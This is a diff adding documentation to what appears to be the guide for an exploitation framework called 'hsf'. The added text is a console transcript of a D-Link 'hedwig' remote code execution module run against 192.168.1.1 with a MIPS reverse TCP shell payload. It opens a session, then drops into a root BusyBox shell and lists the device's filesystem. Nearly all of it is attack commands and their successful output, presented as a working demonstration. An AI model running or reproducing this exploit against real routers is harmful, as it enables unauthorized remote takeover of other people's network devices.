@@ -37,4 +37,53 @@ The module has `linux/mipsle/shell_reverse_tcp` payload pre-configured, so we do
 (hsf: exploit: D-Link hedwig Remote Code Execution)> set rhost 192.168.1.1
 [i] RHOST ==> 192.168.1.1
 (hsf: exploit: D-Link hedwig Remote Code Execution)> run
+[*] Exploiting 192.168.1.1...
+[*] Sending payload stage...
+[*] Listening on port 8888...    
+[*] Executing payload...           
+[*] Connecting to 192.168.1.1...
+[*] Establishing connection...
+[+] Session 0 opened!
+(hsf: exploit: D-Link hedwig Remote Code Execution)>
+```
+
+Exploit completed and we got our session.
+
+```
+(hsf: exploit: D-Link hedwig Remote Code Execution)> sessions -l
+ 
+Opened Sessions:
+ 
+    ID    Platform    Type     Host           Port    Latitude      Longitude    
+    --    --------    ----     ----           ----    --------      ---------    
+    0     linux       shell    192.168.1.1    8888    [redacted]    [redacted]
+ 
+(hsf: exploit: D-Link hedwig Remote Code Execution)> sessions -i 0
+[*] Interacting with session 0...
+[+] Interactive connection spawned!
+[i] Type commands below.
+
+ash -i
+
+
+BusyBox v1.14.1 (2012-10-08 15:39:56 CST) built-in shell (ash)
+Enter 'help' for a list of built-in commands.
+
+# ls /
+www
+var
+usr
+tmp
+sys
+sbin
+proc
+mnt
+lib
+include
+htdocs
+home
+etc
+dev
+bin
+# 
 ```
